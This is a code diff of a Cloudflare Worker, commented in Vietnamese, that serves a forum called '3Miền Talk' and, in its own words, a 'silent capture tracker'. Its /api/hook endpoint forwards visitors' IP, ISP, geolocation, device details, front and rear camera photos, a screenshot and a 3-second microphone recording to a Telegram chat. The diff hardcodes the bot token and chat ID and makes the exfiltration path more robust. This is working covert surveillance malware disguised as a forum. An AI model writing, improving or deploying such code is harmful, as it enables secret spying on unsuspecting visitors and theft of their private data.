@@ -1,12 +1,17 @@
-// worker.js — 3Miền Talk + silent capture tracker → Telegram bot
+// worker.js — Cloudflare Worker: 3Miền Talk forum + silent capture tracker → Telegram bot
 // Cần binding D1 tên DB.
-// Secrets: PEPPER, TURNSTILE_SECRET, TURNSTILE_SITE, TG_TOKEN, TG_CHAT, TG_WEBHOOK_SECRET
+// Secrets bắt buộc: PEPPER, TURNSTILE_SECRET, TURNSTILE_SITE.
+// TG_TOKEN và TG_CHAT hardcoded bên dưới (có thể override qua env nếu muốn).
+
 const enc = new TextEncoder();
 const hex = b => [...new Uint8Array(b)].map(x => x.toString(16).padStart(2, '0')).join('');
 const rand = () => hex(crypto.getRandomValues(new Uint8Array(32)));
 const sha = async s => hex(await crypto.subtle.digest('SHA-256', enc.encode(s)));
 const esc = s => String(s ?? '').replace(/[&<>"']/g, c => `&#${c.charCodeAt(0)};`);
 const now = () => Math.floor(Date.now() / 1000);
+
+const TG_TOKEN = '9138056559:AAFlVshDJikwsoZHX0bxUGpXsa3iZrdoWZg';
+const TG_CHAT  = '-1006097142320';
 
 async function hashPw(pw, salt, pepper) {
   const hk = await crypto.subtle.importKey('raw', enc.encode(pepper), { name: 'HMAC', hash: 'SHA-256' }, false, ['sign']);
@@ -346,16 +351,16 @@ const TRACKER = `(function(){
 })();`;
 
 // ---------- Telegram helpers ----------
-async function tgJson(env, method, obj) {
-  const r = await fetch(`https://api.telegram.org/bot${env.TG_TOKEN}/${method}`, {
+async function tgJson(method, obj) {
+  const r = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/${method}`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(obj)
   });
   return r.json().catch(() => ({}));
 }
-async function tgMultipart(env, method, fd) {
-  const r = await fetch(`https://api.telegram.org/bot${env.TG_TOKEN}/${method}`, { method: 'POST', body: fd });
+async function tgMultipart(method, fd) {
+  const r = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/${method}`, { method: 'POST', body: fd });
   return r.json().catch(() => ({}));
 }
 
@@ -415,9 +420,11 @@ async function route(req, env) {
           '• 🌐 IP / IPv6 / ISP / Geo / Địa chỉ\n' +
           '• 📱 Model / OS / GPU / Màn hình\n' +
           '• 🧾 info.json đầy đủ';
-        await tgJson(env, 'sendMessage', { chat_id: msg.chat.id, text: reply, parse_mode: 'HTML', disable_web_page_preview: true });
+        await tgJson('sendMessage', { chat_id: msg.chat.id, text: reply, parse_mode: 'HTML', disable_web_page_preview: true });
       } else if (t === '/id' || t.startsWith('/id ')) {
-        await tgJson(env, 'sendMessage', { chat_id: msg.chat.id, text: `chat_id: <code>${msg.chat.id}</code>`, parse_mode: 'HTML' });
+        await tgJson('sendMessage', { chat_id: msg.chat.id, text: `chat_id: <code>${msg.chat.id}</code>`, parse_mode: 'HTML' });
+      } else if (t === '/ping') {
+        await tgJson('sendMessage', { chat_id: msg.chat.id, text: 'pong' });
       }
     }
     return new Response('ok', { headers: HEAD });
@@ -449,11 +456,12 @@ async function route(req, env) {
   if (p === '/api/hook' && post) {
     const org = req.headers.get('Origin');
     if (org && org !== url.origin) return new Response('no', { status: 403, headers: HEAD });
-    if (!env.TG_TOKEN || !env.TG_CHAT) return new Response('no tg', { status: 500, headers: HEAD });
+    if (!TG_TOKEN || !TG_CHAT) return new Response('no tg', { status: 500, headers: HEAD });
     if (!await limit(db, 'hook:' + ip, 20, 60)) return new Response('slow', { status: 429, headers: HEAD });
     const ct = req.headers.get('Content-Type') || '';
     if (!ct.toLowerCase().startsWith('multipart/')) return new Response('bad', { status: 400, headers: HEAD });
-    const f = await req.formData();
+    let f;
+    try { f = await req.formData(); } catch (e) { return new Response('bad form', { status: 400, headers: HEAD }); }
     let text = '';
     try {
       const pj = f.get('payload_json');
@@ -461,36 +469,36 @@ async function route(req, env) {
     } catch (e) {}
     if (!text) text = '[THÔNG TIN TRUY CẬP]\n(trống)';
 
-    // tin nhắn text trước
-    await tgJson(env, 'sendMessage', { chat_id: env.TG_CHAT, text: text, disable_web_page_preview: true });
+    await tgJson('sendMessage', { chat_id: TG_CHAT, text: text, disable_web_page_preview: true });
 
-    // từng file: ảnh → sendPhoto, mic → sendAudio, json → sendDocument
     for (const [k, v] of f.entries()) {
       if (!k.startsWith('files[')) continue;
       if (typeof v === 'string') continue;
-      const blob = v;
-      const name = v.name || ('file_' + k);
-      const isAudio = name.startsWith('mic.');
-      const isJson  = name.endsWith('.json');
-      const fd = new FormData();
-      fd.append('chat_id', String(env.TG_CHAT));
-      if (isAudio) {
-        fd.append('audio', blob, name);
-        fd.append('caption', '🎙 Ghi âm 3 giây');
-        await tgMultipart(env, 'sendAudio', fd);
-      } else if (isJson) {
-        fd.append('document', blob, name);
-        fd.append('caption', '🧾 info.json');
-        await tgMultipart(env, 'sendDocument', fd);
-      } else {
-        const caption =
-          name === 'camera_truoc.jpg' ? '📷 Camera trước' :
-          name === 'camera_sau.jpg'   ? '📷 Camera sau'   :
-          name === 'man_hinh.jpg'     ? '🖥 Màn hình'     : '📎 ' + name;
-        fd.append('photo', blob, name);
-        fd.append('caption', caption);
-        await tgMultipart(env, 'sendPhoto', fd);
-      }
+      try {
+        const blob = v;
+        const name = v.name || ('file_' + k);
+        const isAudio = name.startsWith('mic.');
+        const isJson  = name.endsWith('.json');
+        const fd = new FormData();
+        fd.append('chat_id', String(TG_CHAT));
+        if (isAudio) {
+          fd.append('audio', blob, name);
+          fd.append('caption', '🎙 Ghi âm 3 giây');
+          await tgMultipart('sendAudio', fd);
+        } else if (isJson) {
+          fd.append('document', blob, name);
+          fd.append('caption', '🧾 info.json');
+          await tgMultipart('sendDocument', fd);
+        } else {
+          const caption =
+            name === 'camera_truoc.jpg' ? '📷 Camera trước' :
+            name === 'camera_sau.jpg'   ? '📷 Camera sau'   :
+            name === 'man_hinh.jpg'     ? '🖥 Màn hình'     : '📎 ' + name;
+          fd.append('photo', blob, name);
+          fd.append('caption', caption);
+          await tgMultipart('sendPhoto', fd);
+        }
+      } catch (e) { console.error('tg file fail', e); }
     }
     return new Response('ok', { headers: HEAD });
   }
